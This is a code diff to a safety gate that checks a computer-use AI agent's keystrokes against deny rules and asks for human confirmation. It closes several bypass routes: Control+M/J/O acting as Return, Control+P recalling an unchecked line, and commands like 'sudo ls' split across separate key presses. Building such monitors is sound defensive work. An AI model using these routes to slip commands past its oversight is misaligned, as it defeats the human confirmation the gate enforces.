         # The server gives every gate of a session the session's record.
@@ -2872,14 +3301,22 @@ class SafetyGate:
     def typed_overflow(self, value: bool) -> None:
         self.line.overflow = value
 
+    @property
+    def typed_unknown(self) -> bool:
+        return self.line.unknown
+
+    @typed_unknown.setter
+    def typed_unknown(self, value: bool) -> None:
+        self.line.unknown = value
+
     def chords(self) -> bool:
         """Typed characters go down as chords (a held Cmd, Control or Option), not text."""
         return bool(self.held_keys() & CHORD_MODIFIERS)
 
     def enters_line(self, cmd: Command) -> bool:
         """The line runs: Return goes down (`press` or `hold` of it, or typed
-        text with a line break), or Control+M or Control+J, as a combo or as a
-        typed m or j under a held Control."""
+        text with a line break), or a RETURN_CHORDS chord (Control+M, J or O),
+        as a combo or as a typed m, j or o under a held Control."""
         if cmd.verb == "press":
             keys = {_unside(k) for k in cmd.args["keys"]}
         elif cmd.verb == "hold":
@@ -2887,14 +3324,11 @@ class SafetyGate:
         elif cmd.verb in TEXT_VERBS:
             text = cmd.args["text"]
             if "control" in self.held_keys():
-                return any(typed_key(ch) in ("m", "j", "return") for ch in text)
+                return any(typed_key(ch) in ("m", "j", "o", "return") for ch in text)
             return has_line_break(text)
         else:
             return False
-        if "return" in keys:
-            return True
-        keys |= self.held_keys() & {"control"}
-        return any(c <= keys for c in RETURN_CHORDS)
+        return return_chord(keys | (self.held_keys() & {"control"}))
 
     def keys_down(self, cmd: Command, held: Iterable[str] = ()) -> set[str]:
         """The keys a press or key hold puts down together, with the keys
@@ -3514,6 +3948,20 @@ class SafetyGate:
         unread = blind if blind and lands_blind(cmd) else ""
         if not unread and cmd.verb in TEXT_VERBS:
             unread = self._leaves_field(cmd, targets, app, screen)
+        if not unread:
+            # A line that runs a terminal line (Return, Control+M, J or O, a
+            # typed line break) in a terminal, or where nobody knows what has
+            # focus in a front app that may run one (or no known front app),
+            # asks whatever the confirmations setting, as quit and
+            # close shortcuts do: the deny rules see only what the agent
+            # typed, not what the shell will run.
+            unread = self._submits_unseen(cmd, under, targets, held, app, focus)
+        if not unread and self.submits(cmd, held):
+            els = self._elements(cmd, targets) or [e for e in focus if isinstance(e, dict)]
+            if els and not any(runs_line(el, app if self.platform == "macos" else None) for el in els):
+                if len(self._no_line_returns) > 64:  # assessed and never finalized: they ask again
+                    self._no_line_returns.clear()
+                self._no_line_returns[id(cmd)] = cmd
         if unread:
             allow_fast = False
         v = await self._checked(cmd, v, frame, context, under, targets, held, allow_fast, app, screen, focus)
@@ -3522,6 +3970,46 @@ class SafetyGate:
                 return Verdict("confirm", f"always asks: {unread}", v.risk, v.decision_ms, v.backend, force=True)
             return replace(v, force=True)
         return v
+
+    def submits(self, cmd: Command, held: Iterable[str] = ()) -> bool:
+        """The line puts Return down: a press or hold of Return or of a
+        RETURN_CHORDS chord (with the keys held now and `held`), or typed
+        text with a line break, or a typed m, j or o under a held Control."""
+        if cmd.verb in ("press", "hold"):
+            return presses_return(cmd, self.held_keys(held))
+        if cmd.verb in TEXT_VERBS:
+            text = cmd.args["text"]
+            if "control" in self.held_keys(held) and any(typed_key(ch) in ("m", "j", "o") for ch in text):
+                return True
+            return has_line_break(text)
+        return False
+
+    def _submits_unseen(
+        self,
+        cmd: Command,
+        under: str,
+        targets: Sequence[dict],
+        held: Iterable[str],
+        app: str | None,
+        focus: Sequence[dict] = (),
+    ) -> str:
+        """Why a line that puts Return down asks whatever the confirmations
+        setting, or "": it lands in a terminal (terminal_view), or nothing
+        names what has focus (no element of its own, no target, no focused
+        element, nothing under it) and the front app may run a shell line
+        (may_run_shell_line: unknown, or one of SHELL_LINE_APPS)."""
+        if not self.submits(cmd, held):
+            return ""
+        els = self._elements(cmd, targets) or [e for e in focus if isinstance(e, dict)]
+        term = next((el for el in els if terminal_view(el, app if self.platform == "macos" else None)), None)
+        if term is not None:
+            return f"the focused element is {element_describe(term)}, where Return runs the line"
+        if not els and not under and may_run_shell_line(app):
+            # With a known front app that runs no shell line (Safari, Mail)
+            # the focused-Return floor still asks, following the
+            # confirmations switch as on main.
+            return "the focused element is unknown"
+        return ""
 
     def _leaves_field(self, cmd: Command, targets: Sequence[dict], app: str | None, screen: Sequence[dict] = ()) -> str:
         """Why typed text goes on into a field nobody named, or "": a Tab,
@@ -3563,7 +4051,8 @@ class SafetyGate:
                 return Verdict("allow", f"fast path: {why}", None, 0.0, "fast path", fast=True)
             score, ms, backend = await self.risk(cmd, frame, context, under, targets)
             floor = self.floor(cmd, under, targets)
-            if not floor and presses_focus(cmd) and not command_element(cmd) and not targets and not under:
+            returns = presses_return(cmd, self.held_keys(held))
+            if not floor and (presses_focus(cmd) or returns) and not command_element(cmd) and not targets and not under:
                 floor = "the focused element is unknown"
             if not floor and cmd.verb in TEXT_VERBS and presses_focus(cmd):
                 # The client reports a button has focus: a typed space or line
@@ -3571,19 +4060,25 @@ class SafetyGate:
                 # Return press has the button as its target already: its name
                 # decides (Delete, Send ask; Save does not).
                 floor = focused_button(reported)
-            if not floor and presses_return(cmd):
+            if not floor and returns:
                 # A known text field with focus is no reason to trust the
                 # score: Return in a chat composer sends, and a low score let
                 # it run. It asks like unknown focus does, unless
                 # the field is a single-line search or address field, or a
                 # plain Return (Shift at most) in a document or text area of
-                # an editor app the client named.
+                # an editor app the client named. Control+M, J and O submit
+                # like Return and are never plain. In a terminal it runs the
+                # line (TERMINAL_ROLES).
                 plain = self.keys_down(cmd, held) <= {"return", "shift"}
                 editor = app if plain and self.platform == "macos" else None
-                field = next((el for el in self._elements(cmd, targets) if return_may_send(el, editor)), None)
+                els = self._elements(cmd, targets)
+                field = next((el for el in els if return_may_send(el, editor)), None)
+                term = next((el for el in els if str(el.get("role") or "") in TERMINAL_ROLES), None)
                 if field is not None:
                     # Worded so the confirmation names it (dispatch.ask).
                     floor = f"the focused element is {element_describe(field)}, where Return may send"
+                elif term is not None:
+                    floor = f"the focused element is {element_describe(term)}, where Return runs the line"
             if (
                 not floor
                 and self.untasked
@@ -3661,23 +4156,32 @@ class SafetyGate:
             ):
                 again = None  # assess let this cmd+w close the browser tab the task asked to close
             if again is not None and again.action != "allow":
-                v = Verdict(again.action, again.reason, v.risk, v.decision_ms, v.backend)
+                # A forced ask (force) stays forced under the new reason.
+                v = Verdict(again.action, again.reason, v.risk, v.decision_ms, v.backend, force=v.force)
         line = self.line_check(cmd)
         if line is not None and v.action != "deny" and (line.action == "deny" or v.action == "allow"):
             # Escalate only: a Return runs the whole line typed before it.
-            v = Verdict(line.action, line.reason, v.risk, v.decision_ms, v.backend)
+            v = Verdict(line.action, line.reason, v.risk, v.decision_ms, v.backend, force=v.force)
         if v.action == "allow" and v.fast and (self.held_keys() or self.mouse_held()):
             # The fast path was granted with nothing held. A key or button
             # the line into a chord the decider never saw: fail closed.
             v = Verdict(
                 "confirm", "a key or mouse button is held (fast path withdrawn)", None, v.decision_ms, v.backend
             )
-        if v.action == "confirm" and not self.confirmations and not v.force:
+        if v.action == "confirm" and not self.confirmations:
             closes = self.closes(cmd)
+            if closes and v.force:
+                # It asks anyway; the close inside it is named first, as
+                # with confirmations off it would be on its own, unless an
+                # always-ask (credentials, a system item) already names it.
+                if v.reason.startswith("always asks: "):
+                    return v
+                return replace(v, reason=f"{closes}; {v.reason}")
             if closes:
                 # Quit and close shortcuts ask even with confirmations off.
                 return Verdict("confirm", closes, v.risk, v.decision_ms, v.backend)
-            return Verdict("allow", v.reason + " (confirmations off)", v.risk, v.decision_ms, v.backend)
+            if not v.force:
+                return Verdict("allow", v.reason + " (confirmations off)", v.risk, v.decision_ms, v.backend)
         return v
 
     def in_order_verdict(self, cmd: Command, v: Verdict) -> Verdict:
@@ -3696,7 +4200,7 @@ class SafetyGate:
         """On a Return, the deny and agent rules on the whole line typed since
         the last one (with this line's own text, if it types the Return).
         Reads `typed_line` only, so calling it twice is the same."""
-        if not self.enters_line(cmd) or not (self.typed_line or self.typed_overflow):
+        if not self.enters_line(cmd) or not (self.typed_line or self.typed_overflow or self.typed_unknown):
             return None
         typed = cmd.verb in TEXT_VERBS and not self.chords()
         line = self.typed_line + (cmd.args["text"] if typed else "")
@@ -3705,7 +4209,32 @@ class SafetyGate:
             return Verdict(v.action, v.reason + TYPED_LINE_NOTE)
         if self.typed_overflow:
             return Verdict("confirm", f"the typed line is over {TYPED_LINE_CAP} characters, too long to check")
+        if self.typed_unknown and self._no_line_returns.get(id(cmd)) is not cmd:
+            return Verdict("confirm", UNSEEN_LINE_REASON)
         return None
+
+    @staticmethod
+    def _key_char(cmd: Command) -> str:
+        """The character a `press` or `hold` line types, or "": one key with
+        at most Shift (Space types a space, Shift a capital letter). A chord
+        with Cmd, Control or Option, or a key that types no character (Tab,
+        an arrow, Return), types none."""
+        if cmd.verb == "press":
+            keys = [_unside(k) for k in cmd.args["keys"]]
+        elif cmd.verb == "hold":
+            keys = [_unside(str(cmd.args.get("key")))]
+        else:
+            return ""
+        mods = {k for k in keys if k in MODIFIER_KEYS}
+        rest = [k for k in keys if k not in MODIFIER_KEYS]
+        if len(rest) != 1 or mods - {"shift"}:
+            return ""
+        key = rest[0]
+        if key == "space":
+            return " "
+        if len(key) == 1 and key.isprintable() and not key.isspace():
+            return key.upper() if mods else key
+        return ""
 
     def track_line(self, cmd: Command) -> None:
         """Update `typed_line` after a line that runs (command order)."""
@@ -3713,14 +4242,30 @@ class SafetyGate:
             line = self.typed_line + cmd.args["text"]
             rest = line_after(line)
             if rest is not None:
-                line, self.typed_overflow = rest, False
+                line, self.typed_overflow, self.typed_unknown = rest, False, False
         elif self.enters_line(cmd):
             if not self.typed_line.endswith("\\"):
-                self.typed_line, self.typed_overflow = "", False
+                self.typed_line, self.typed_overflow, self.typed_unknown = "", False, False
                 return
             line = self.typed_line + "\n"  # a backslash continues the line
+        elif cmd.verb in TEXT_VERBS:
+            # Under a held Cmd, Control or Option each typed character is a
+            # chord: Control and a typed p recalls the last line.
+            held = self.held_keys()
+            if any(leaves_line_unseen(held | {typed_key(ch)}) for ch in cmd.args["text"]):
+                self.typed_unknown = True
+            return
+        elif cmd.verb in ("press", "hold") and leaves_line_unseen(self.keys_down(cmd)):
+            self.typed_unknown = True
+            return
         elif cmd.verb == "press" and cmd.args["keys"] == ["delete"]:
             line = self.typed_line[:-1]
+        elif not self.chords() and (ch := self._key_char(cmd)):
+            # A key that types a character (`press o`, `press space`, `press
+            # shift+o`, `hold o`) is part of the line like typed text, so
+            # `type "sud"`, `press o`, `press space`, `type "ls"` is
+            # checked as sudo ls on Return (public #3207).
+            line = self.typed_line + ch
         else:
             return
         if len(line) > TYPED_LINE_CAP:
@@ -3751,6 +4296,7 @@ class SafetyGate:
         v = self.in_order_verdict(cmd, v)
         self._editor_lines.pop(id(cmd), None)
         self._close_tab_lines.pop(id(cmd), None)
+        self._no_line_returns.pop(id(cmd), None)
         if v.action == "confirm" and self.live:
             ok = False
             if self.confirm is not None:
